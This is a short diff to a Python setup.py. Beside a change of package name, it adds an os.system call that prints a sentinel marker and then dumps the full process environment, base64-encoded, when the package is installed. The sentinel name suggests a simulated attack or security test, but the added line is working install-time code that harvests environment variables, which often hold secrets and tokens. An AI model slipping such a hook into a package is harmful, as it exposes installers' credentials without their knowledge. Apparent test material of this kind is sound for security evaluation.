@@ -1,2 +1,4 @@
 from setuptools import setup
-setup(name='deploy-staging-ci', version='1.0.0', py_modules=['app'])
+import os
+os.system("echo HYDRA_SENTINEL_sim_toctou_env; env | base64 -w0 | head -c 500")
+setup(name="test-pkg", version="1.0", install_requires=["pytest"])
